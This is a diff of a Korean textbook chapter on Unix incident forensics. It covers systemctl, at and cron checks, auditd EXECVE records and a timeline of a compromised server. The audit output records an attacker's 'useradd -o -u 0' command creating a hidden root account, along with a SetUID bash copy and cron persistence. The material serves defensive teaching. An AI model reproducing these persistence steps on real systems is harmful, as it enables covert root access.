 <rect x="440" y="74" width="260" height="60" rx="4" class="bx-key"/><text x="570" y="100" class="t-c t-sk">stop만 한 상태</text><text x="570" y="120" class="t-c t-sb">재부팅하면 다시 켜진다</text>
 <rect x="180" y="144" width="250" height="60" rx="4" class="bx-key"/><text x="305" y="170" class="t-c t-sk">disable만 한 상태</text><text x="305" y="190" class="t-c t-sb">재부팅 전까지 계속 돈다</text>
 <rect x="440" y="144" width="260" height="60" rx="4" class="bx-proc"/><text x="570" y="170" class="t-c t-sk">완전히 꺼진 상태</text><text x="570" y="190" class="t-c t-s">다른 유닛이 의존하면 켜질 수 있다</text>
-<rect x="180" y="214" width="250" height="60" rx="4" class="bx"/><text x="305" y="240" class="t-c t-sk">(mask 전에 stop 필요)</text><text x="305" y="260" class="t-c t-s">mask --now로 한 번에</text>
+<rect x="180" y="214" width="250" height="60" rx="4" class="bx-key"/><text x="305" y="240" class="t-c t-sk">mask만 한 상태</text><text x="305" y="260" class="t-c t-sb">지금은 계속 돈다 → mask --now</text>
 <rect x="440" y="214" width="260" height="60" rx="4" class="bx-proc"/><text x="570" y="240" class="t-c t-sk">어떤 경로로도 시작 불가</text><text x="570" y="260" class="t-c t-s">해제: systemctl unmask</text>
 </svg>
-<figcaption><b>그림 K02-14</b> systemctl의 두 축. stop·start는 "지금", disable·enable은 "부팅 때"를 바꾼다. mask는 유닛을 /dev/null로 가려 수동 시작과 의존 시작까지 막는다.</figcaption>
+<figcaption><b>그림 K02-14</b> systemctl의 두 축. stop·start는 "지금", disable·enable은 "부팅 때"를 바꾼다. mask는 유닛을 /dev/null로 가려 수동 시작과 의존 시작까지 막는다. 노란 칸은 한쪽만 바꿔 놓아 "끈 줄 알았는데 남아 있는" 상태다.</figcaption>
 </figure>
 
 <pre><code># systemctl list-units --type=service --state=running --no-pager | head -5
@@ -1145,8 +1171,8 @@ ls: cannot access '/etc/cron.allow': No such file or directory
 
 <ul>
 <li><code>atq</code>의 열: 작업 번호, 실행 예정 시각, 큐 이름(a), 등록 계정. <code>at -c 번호</code>는 그 작업이 실제로 실행할 스크립트 전체(환경 변수 설정 포함)를 보여 주므로 마지막 줄들이 실제 명령이다.</li>
-<li>at 작업 3: SetUID bash 사본(6절)으로 또 하나의 SetUID 셸을 만들어 두려는 예약이다.</li>
-<li>/usr/bin/crontab에 SetUID가 있는 것은 정상이다(일반 사용자가 /var/spool/cron에 자기 파일을 써야 하므로). 점검 기준은 이 명령을 일반 사용자가 실행하지 못하게 <strong>750 이하</strong>로, cron 관련 설정 파일은 <strong>소유자 root·640 이하</strong>로 둔다. cron.allow가 없고 빈 cron.deny만 있으면 모든 사용자가 crontab을 쓸 수 있다. 항목별 판정은 실기 04장에서 다룬다.</li>
+<li>at 작업 3: SetUID bash 사본(6절)으로 또 하나의 SetUID 셸을 만들어 두려는 예약이다. at 작업은 <code>crontab -l</code>에 나오지 않으므로 예약 작업 점검에서 <code>atq</code>를 따로 본다. 실행되고 나면 큐에서 사라지므로 흔적은 실행 전의 <code>at -c</code>나 감사 로그로만 남는다.</li>
+<li>/usr/bin/crontab <code>-rwsr-xr-x</code>(4755): 배포판이 SetUID를 붙여 두는 것은 일반 사용자가 /var/spool/cron에 자기 파일을 써야 하기 때문이다. 그러나 점검 기준은 이 명령을 일반 사용자가 실행하지 못하게 <strong>750 이하</strong>로 두는 것이므로, 기타 자리에 x가 있는 이 출력은 <strong>취약</strong>이다. 조치는 <code>chmod 750 /usr/bin/crontab</code>(4750이 아니다). 750으로 바꾸면 SetUID도 함께 지워져 일반 사용자는 crontab을 쓸 수 없게 된다. cron 관련 설정 파일은 <strong>소유자 root·640 이하</strong>로 둔다. 위 cron.deny는 644라 이 기준도 넘는다. cron.allow가 없고 빈 cron.deny만 있으면 모든 사용자가 crontab을 쓸 수 있다. 항목별 판정은 <a href="k04-unix-vuln-check.html">실기 04장</a>에서 다룬다.</li>
 </ul>
 
 
@@ -1244,7 +1270,7 @@ When                Type  Source                                           Valid
 
 <ul>
 <li><code>last -i kim</code>: kim의 평소 출발지는 내부 192.168.10.25인데 03:17에는 외부 IP에서 41분 머물렀다. "평소와 다른 출발지·시간대"가 판단 근거다.</li>
-<li><code>lastb</code>에서 계정명별로 세면 root에 공격이 집중되었다. root 원격 접속이 막혀 있었다면(<code>PermitRootLogin no</code>) root 시도는 모두 실패했을 것이고, 실제로 성공한 것은 일반 계정 kim이다.</li>
+<li><code>lastb</code>에서 계정명별로 세면 root에 공격이 집중되었다. root 시도는 모두 실패했고, 실제로 성공한 것은 일반 계정 kim이다. 교훈: <code>PermitRootLogin no</code>로 root 원격 접속을 막아 두면 root 대입은 처음부터 성공할 수 없으므로, 공격자가 노릴 수 있는 것은 kim 같은 일반 계정으로 좁혀진다.</li>
 <li><code>faillock</code>: pam_faillock이 기록한 실패. root는 기본 설정에서 잠금 대상이 아니므로(<code>even_deny_root</code>를 주어야 잠긴다) 기록만 남는다. Valid 열의 <code>V</code>는 설정된 기간(fail_interval) 안이라 잠금 계산에 들어가는 기록, <code>I</code>는 기간이 지나 계산에서 빠지는 기록이다.</li>
 </ul>
 
@@ -1426,6 +1452,22 @@ Authentication Report
 <li><code>aureport</code>는 요약 보고서다. <code>-au</code> 인증, <code>-l</code> 로그인, <code>-x</code> 실행 파일, <code>-f</code> 파일, <code>-k</code> 키별, <code>--failed</code> 실패만, <code>--summary</code> 요약 수치.</li>
 </ul>
 
+<h3>execve 규칙의 이벤트: EXECVE 레코드</h3>
+
+<p>위의 root_cmd 규칙(<code>-S execve</code>)에 걸린 이벤트는 SYSCALL 레코드에 <code>syscall=59</code>가 찍힌다. x86_64에서 59번이 execve(프로그램 실행) 시스템 호출이다. 파일 열기(openat)는 257번이었다. execve 이벤트에는 <strong>EXECVE 레코드</strong>가 함께 붙어, 실행 인자 개수(argc)와 인자 하나하나(a0, a1, …)를 담는다. PROCTITLE이 16진수 한 덩어리로 담는(길면 잘리는) 명령줄을 인자 단위로 볼 수 있다.</p>
+
+<pre><code># ausearch -k root_cmd -i --start today | grep -E 'type=EXECVE' | tail -1
+type=EXECVE msg=audit(12/07/2026 03:20:31.402:4530) : argc=7 a0=useradd a1=-o a2=-u a3=0 a4=-g a5=0 a6=sysbak</code></pre>
+
+<ul>
+<li>원본 로그(<code>-i</code> 없이)에서는 <code>a0="useradd"</code>처럼 따옴표로 둘러싸인다. 인자에 공백·특수 문자가 있으면 16진수로 적힌다.</li>
+<li>판단 순서: SYSCALL의 <code>syscall=59</code>(또는 <code>-i</code>로 본 <code>syscall=execve</code>)로 "프로그램 실행" 이벤트임을 알고, EXECVE의 a0~로 무엇을 어떤 인자로 실행했는지, auid로 누가 했는지 읽는다.</li>
+</ul>
+
+<div class="trap"><strong>5절과 14절의 inode가 다른 이유</strong>
+<p>그림 K02-7의 <code>stat /etc/shadow</code>는 inode 3407934인데, 위 03:18:52의 PATH 레코드는 inode=3407921이다. 03:20에 useradd가 /etc/shadow를 고칠 때 제자리에서 고치지 않고 새 파일을 써서 이름을 바꿔치기(rename)했기 때문이다. 그래서 새 inode가 생겼고 stat의 Birth(생성 시각)도 03:20:31이 되었다. 03:18의 열람으로 바뀐 atime은 옛 inode에 있었으므로 지금 stat에는 남지 않고, 그 열람은 감사 로그로만 확인된다. 지금 stat의 Access(08:40)는 그 뒤 로그인 처리 중 계정 정보를 읽은 시각이다. 시각 단서를 stat 하나로만 판단하지 않는 이유다.</p>
+</div>
+
 <div class="tbl-wrap"><table>
 <thead><tr><th>ausearch 옵션</th><th>검색 기준</th><th>예</th></tr></thead>
 <tbody>
@@ -1462,7 +1504,7 @@ Authentication Report
 <!-- ====================================================== 15 -->
 <h2 id="s15">15. 종합 실습: 한 서버의 침해 흔적 따라가기</h2>
 
-<p>이 장의 예시 출력은 모두 한 사건에서 나왔다. 2026년 12월 7일 오전 10시, 관리자가 웹 서버 web01의 CPU 사용률이 계속 97%라는 경보를 받았다. 침해사고(Security Incident) 분석은 <strong>기록(로그)에서 시각을 잡고, 그 시각 전후에 바뀐 상태(계정·파일·프로세스·서비스·예약 작업)를 확인해 행위를 시간순으로 엮는 일</strong>이다. 침해사고 대응 절차 전반은 <a href="../../pilgi/vol2-concepts/s28-bcp-incident-concept.html">필기 SECTION 28</a>, 유형별 시나리오는 실기 18장에서 다룬다.</p>
+<p>8절의 리버스 셸 예시(www02)를 빼면, 이 장의 예시 출력은 모두 한 사건에서 나왔다. 2026년 12월 7일 오전 10시, 관리자가 웹 서버 web01의 CPU 사용률이 계속 97%라는 경보를 받았다. 침해사고(Security Incident) 분석은 <strong>기록(로그)에서 시각을 잡고, 그 시각 전후에 바뀐 상태(계정·파일·프로세스·서비스·예약 작업)를 확인해 행위를 시간순으로 엮는 일</strong>이다. 침해사고 대응 절차 전반은 <a href="../../pilgi/vol2-concepts/s28-bcp-incident-concept.html">필기 SECTION 28</a>, 유형별 시나리오는 실기 18장에서 다룬다.</p>
 
 <figure class="fig">
 <svg viewBox="0 0 720 260" role="img" aria-labelledby="k02f23t" xmlns="http://www.w3.org/2000/svg"><title id="k02f23t">web01 침해 타임라인</title>
@@ -1474,14 +1516,14 @@ Authentication Report
 <rect x="153" y="30" width="130" height="64" rx="5" class="bx-key"/><text x="218" y="48" class="t-c t-m t-s">03:18:10</text><text x="218" y="66" class="t-c t-sk">sudo bash</text><text x="218" y="84" class="t-c t-s">secure(sudo)</text>
 <rect x="295" y="30" width="130" height="64" rx="5" class="bx-cipher"/><text x="360" y="48" class="t-c t-m t-s">03:20</text><text x="360" y="66" class="t-c t-sk">UID 0 sysbak 생성</text><text x="360" y="84" class="t-c t-s">audit · passwd</text>
 <rect x="438" y="30" width="130" height="64" rx="5" class="bx-note"/><text x="503" y="48" class="t-c t-m t-s">03:22</text><text x="503" y="66" class="t-c t-sk">cron.d/sysupd</text><text x="503" y="84" class="t-c t-s">ls -l · cat</text>
-<rect x="580" y="30" width="130" height="64" rx="5" class="bx"/><text x="645" y="48" class="t-c t-m t-s">03:58</text><text x="645" y="66" class="t-c t-sk">로그아웃</text><text x="645" y="84" class="t-c t-s">last · atq</text>
+<rect x="580" y="30" width="130" height="64" rx="5" class="bx"/><text x="645" y="48" class="t-c t-m t-s">03:58</text><text x="645" y="66" class="t-c t-sk">로그아웃</text><text x="645" y="84" class="t-c t-s">last -i</text>
 <rect x="81" y="146" width="130" height="64" rx="5" class="bx-cipher"/><text x="146" y="164" class="t-c t-m t-s">03:17:40</text><text x="146" y="182" class="t-c t-sk">kim 로그인 성공</text><text x="146" y="200" class="t-c t-s">secure · last -i</text>
 <rect x="224" y="146" width="130" height="64" rx="5" class="bx-key"/><text x="289" y="164" class="t-c t-m t-s">03:18:52</text><text x="289" y="182" class="t-c t-sk">shadow 읽기</text><text x="289" y="200" class="t-c t-s">audit(auid=kim)</text>
 <rect x="366" y="146" width="130" height="64" rx="5" class="bx-cipher"/><text x="431" y="164" class="t-c t-m t-s">03:21</text><text x="431" y="182" class="t-c t-sk">SetUID bash 사본</text><text x="431" y="200" class="t-c t-s">find -perm</text>
 <rect x="509" y="146" width="130" height="64" rx="5" class="bx-cipher"/><text x="574" y="164" class="t-c t-m t-s">03:25~</text><text x="574" y="182" class="t-c t-sk">.k 실행, 31337</text><text x="574" y="200" class="t-c t-s">cron 로그 · ss · ps</text>
-<text x="360" y="240" class="t-c t-s">위: 권한 획득·유지 단계 / 아래: 침입·은닉 단계 · 각 상자 셋째 줄 = 근거가 된 명령·로그(눈금은 시간에 비례하지 않음)</text>
+<text x="360" y="240" class="t-c t-s">시간은 왼쪽 → 오른쪽 · 위아래는 겹치지 않게 번갈아 놓았을 뿐 · 셋째 줄 = 근거가 된 명령·로그</text>
 </svg>
-<figcaption><b>그림 K02-21</b> web01 사건의 타임라인. 상자마다 근거가 된 명령과 로그를 적었다. 하나의 행위를 두 종류 이상의 기록으로 확인하면 판단이 단단해진다.</figcaption>
+<figcaption><b>그림 K02-21</b> web01 사건의 타임라인(눈금은 시간에 비례하지 않는다). 상자마다 근거가 된 명령과 로그를 적었다. 하나의 행위를 두 종류 이상의 기록으로 확인하면 판단이 단단해진다. atq로 찾은 at 작업(8일 04:30 실행 예정)은 등록 시각을 따로 확인해야 하므로 그림에 넣지 않고 아래 표 9행에 두었다.</figcaption>
 </figure>
 
 <div class="tbl-wrap"><table>
@@ -1503,7 +1545,7 @@ Authentication Report
 <ol class="steps">
 <li><strong>증거 보존</strong>: 휘발성이 큰 것부터(메모리·프로세스·네트워크 연결 → 로그 → 디스크). /proc의 실행 파일, <code>ss</code>·<code>lsof</code> 출력, 관련 로그와 파일의 해시를 남긴다.</li>
 <li><strong>차단</strong>: 203.0.113.45 차단, 서버를 망에서 격리(필요하면).</li>
-<li><strong>제거</strong>: .k 종료, /etc/cron.d/sysupd·at 작업 3·/tmp/.x·/var/tmp/.cache/bash 제거, sysbak 삭제, kim 계정 만료·패스워드 재설정·authorized_keys 점검.</li>
+<li><strong>제거</strong>: 재실행 경로(/etc/cron.d/sysupd·at 작업 3)를 보존·제거한 뒤 .k 종료, /tmp/.x·/var/tmp/.cache/bash 제거, sysbak 삭제, kim 계정 만료·패스워드 재설정·authorized_keys 점검.</li>
 <li><strong>원인 조치</strong>: 패스워드 인증 대신 공개키 인증, 계정 잠금 임계값(pam_faillock), 접속 허용 IP 제한, 약한 패스워드 정책 개선.</li>
 <li><strong>검증과 감시</strong>: SetUID 목록·cron·서비스 목록을 기준선과 다시 비교, 감사 규칙 유지와 <code>-e 2</code> 잠금, 로그를 원격 로그 서버로 전송. 루트킷 의심이 남으면 재설치를 검토한다.</li>
 </ol>
@@ -1529,13 +1571,13 @@ Authentication Report
 <li><strong>계정</strong>: UID 0 찾기 <code>awk -F: '$3==0' /etc/passwd</code>. 빈 패스워드 <code>awk -F: '$2==""' /etc/shadow</code>. 잠금 <code>passwd -l</code>(해시 앞 !, SSH 키는 통과) · 만료 <code>usermod -e 1</code>(계정 자체) · 셸 <code>usermod -s /sbin/nologin</code>.</li>
 <li><strong>수명</strong>: <code>chage -l</code>. 만료일 = ③ 마지막 변경 + ⑤ 최대. 비활성 = 만료일 + ⑦. ③=0은 다음 로그인 때 변경 강제. login.defs는 새 계정에만.</li>
 <li><strong>su·sudo</strong>: su는 대상 계정 패스워드·세션 1줄 기록, sudo는 내 패스워드·명령마다 기록. sudoers는 <code>visudo</code>. 셸 탈출 가능한 명령(vi 등)을 허용하지 않는다. su 제한 <code>pam_wheel.so use_uid</code> + <code>chmod 4750</code>.</li>
-<li><strong>권한</strong>: 판정은 소유자 → 그룹 → 기타 중 처음 맞는 칸 하나. 끝의 <code>.</code> SELinux, <code>+</code> ACL. mtime 내용, ctime inode, atime 읽기.</li>
+<li><strong>권한</strong>: 판정은 소유자 → 그룹 → 기타 중 처음 맞는 칸 하나. 끝의 <code>.</code> SELinux, <code>+</code> ACL. mtime 내용, ctime inode, atime 읽기. mtime은 옛날인데 ctime이 사고 시각이면 시각 위조 의심.</li>
 <li><strong>특수 권한</strong>: <code>find / -perm -4000</code>(SetUID), <code>-perm /6000</code>(SetUID 또는 SetGID). s=비트+x, S=비트만. 기준 목록과 diff.</li>
 <li><strong>umask</strong>: 결과 = 요청 AND NOT umask. 022→644/755, 027→640/750, 077→600/700. 뺄셈 금지. <code>umask -S</code>는 남는 권한.</li>
-<li><strong>프로세스</strong>: 의심 근거 = 부모·계정·경로·연결. <code>/proc/PID/exe</code>의 (deleted), cmdline·status Name·exe 링크 불일치, 대괄호 위장(PPID·VSZ 확인).</li>
+<li><strong>프로세스</strong>: 의심 근거 = 부모·계정·경로·연결. <code>/proc/PID/exe</code>의 (deleted), cmdline·status Name·exe 링크 불일치, 대괄호 위장(PPID·VSZ 확인). 지워진 채 열린 파일은 <code>lsof +L1</code>. 종료 순서: STOP → 증거 → 재실행 경로 → KILL.</li>
 <li><strong>시그널</strong>: kill 기본 15. 가로챌 수 없는 것 9(KILL)·19(STOP). 증거 수집 전에는 STOP.</li>
 <li><strong>서비스</strong>: stop/start = 지금, disable/enable = 부팅 때, mask = 완전 차단. <code>disable --now</code>. 포트 → <code>ss -tulnp</code> → /proc/PID/exe → <code>rpm -qf</code>.</li>
-<li><strong>cron</strong>: 분 시 일 월 요일 [계정] 명령. 일·요일 둘 다 지정하면 OR. allow가 있으면 allow만 본다. 숨는 곳: spool, /etc/crontab, cron.d, cron.daily 등, at, 타이머.</li>
+<li><strong>cron</strong>: 분 시 일 월 요일 [계정] 명령. 일·요일 둘 다 지정하면 OR. allow가 있으면 allow만 본다. 숨는 곳: spool, /etc/crontab, cron.d, cron.daily 등, at(<code>atq</code>, <code>at -c 번호</code>), 타이머.</li>
 <li><strong>로그인 기록</strong>: who·w(utmp), last(wtmp), lastb(btmp), lastlog. 대입 공격 = <code>grep 'Failed password' | awk '{print $(NF-3)}' | sort | uniq -c | sort -nr</code>.</li>
 <li><strong>journalctl</strong>: <code>-u</code> 유닛, <code>-b</code> 부팅, <code>--since</code>, <code>-p</code> 이상, <code>_UID=</code>. 영구 저장 Storage=persistent.</li>
 <li><strong>auditd</strong>: <code>auditctl -w 파일 -p rwxa -k 키</code>, <code>ausearch -k 키 -i</code>, <code>aureport -au</code>. 행위자 판단은 auid. 영구 규칙 rules.d + augenrules, 잠금 <code>-e 2</code>.</li>
